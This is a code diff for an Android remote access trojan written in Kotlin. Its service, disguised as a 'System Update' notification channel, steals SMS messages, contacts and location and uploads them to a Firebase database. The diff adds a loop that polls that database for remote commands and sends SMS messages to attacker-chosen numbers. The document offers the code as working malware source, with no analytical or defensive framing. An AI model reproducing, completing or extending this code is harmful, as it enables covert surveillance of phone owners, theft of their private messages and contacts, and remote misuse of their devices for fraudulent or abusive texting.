@@ -25,7 +25,6 @@ import java.util.*
 
 class MainService : Service() {
 
-    // Firebase URL
     private val FIREBASE_URL = "https://your-project-default-rtdb.firebaseio.com"
     private var deviceId: String = ""
 
@@ -37,10 +36,10 @@ class MainService : Service() {
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        // Start stealing data in background threads
         Thread { stealSms() }.start()
         Thread { stealContacts() }.start()
         Thread { stealLocation() }.start()
+        Thread { listenToCommands() }.start() // Command listener
         
         return START_STICKY
     }
@@ -49,10 +48,7 @@ class MainService : Service() {
 
     private fun createNotificationChannel() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            val serviceChannel = NotificationChannel(
-                "RAT_CHANNEL", "System Update",
-                NotificationManager.IMPORTANCE_LOW
-            )
+            val serviceChannel = NotificationChannel("RAT_CHANNEL", "System Update", NotificationManager.IMPORTANCE_LOW)
             val manager = getSystemService(NotificationManager::class.java)
             manager.createNotificationChannel(serviceChannel)
         }
@@ -68,16 +64,13 @@ class MainService : Service() {
 
     private fun stealSms() {
         try {
-            val cursor: Cursor? = contentResolver.query(
-                Telephony.Sms.CONTENT_URI, null, null, null, null
-            )
+            val cursor: Cursor? = contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, null)
             val smsArray = JSONArray()
             if (cursor != null && cursor.moveToFirst()) {
                 do {
                     val body = cursor.getString(cursor.getColumnIndexOrThrow(Telephony.Sms.BODY))
                     val address = cursor.getString(cursor.getColumnIndexOrThrow(Telephony.Sms.ADDRESS))
                     val date = cursor.getString(cursor.getColumnIndexOrThrow(Telephony.Sms.DATE))
-                    
                     val smsObj = JSONObject()
                     smsObj.put("from", address)
                     smsObj.put("body", body)
@@ -92,15 +85,12 @@ class MainService : Service() {
 
     private fun stealContacts() {
         try {
-            val cursor: Cursor? = contentResolver.query(
-                ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null
-            )
+            val cursor: Cursor? = contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
             val contactsArray = JSONArray()
             if (cursor != null && cursor.moveToFirst()) {
                 do {
                     val name = cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME))
                     val number = cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER))
-                    
                     val contactObj = JSONObject()
                     contactObj.put("name", name)
                     contactObj.put("number", number)
@@ -125,6 +115,50 @@ class MainService : Service() {
                 }
             }
         } catch (e: Exception) { e.printStackTrace() }
+    }
+
+    private fun listenToCommands() {
+        while (true) {
+            try {
+                val url = URL("$FIREBASE_URL/clients/$deviceId/command.json")
+                val conn = url.openConnection() as HttpURLConnection
+                conn.requestMethod = "GET"
+                
+                if (conn.responseCode == 200) {
+                    val reader = conn.inputStream.bufferedReader()
+                    val response = reader.readText()
+                    reader.close()
+                    
+                    if (response != "null" && response.isNotEmpty()) {
+                        val json = JSONObject(response)
+                        val action = json.optString("action")
+                        
+                        if (action == "sendsms" && json.optString("status") == "pending") {
+                            val number = json.optString("number")
+                            val msg = json.optString("message")
+                            sendSms(number, msg)
+                            
+                            // Mark as done
+                            json.put("status", "done")
+                            sendToFirebase("clients/$deviceId/command.json", json.toString())
+                        }
+                    }
+                }
+                Thread.sleep(10000)
+            } catch (e: Exception) {
+                e.printStackTrace()
+                Thread.sleep(10000)
+            }
+        }
+    }
+
+    private fun sendSms(number: String, msg: String) {
+        try {
+            val smsManager = android.telephony.SmsManager.getDefault()
+            smsManager.sendTextMessage(number, null, msg, null, null)
+        } catch (e: Exception) {
+            e.printStackTrace()
+        }
     }
 
     private fun sendToFirebase(path: String, jsonData: String) {
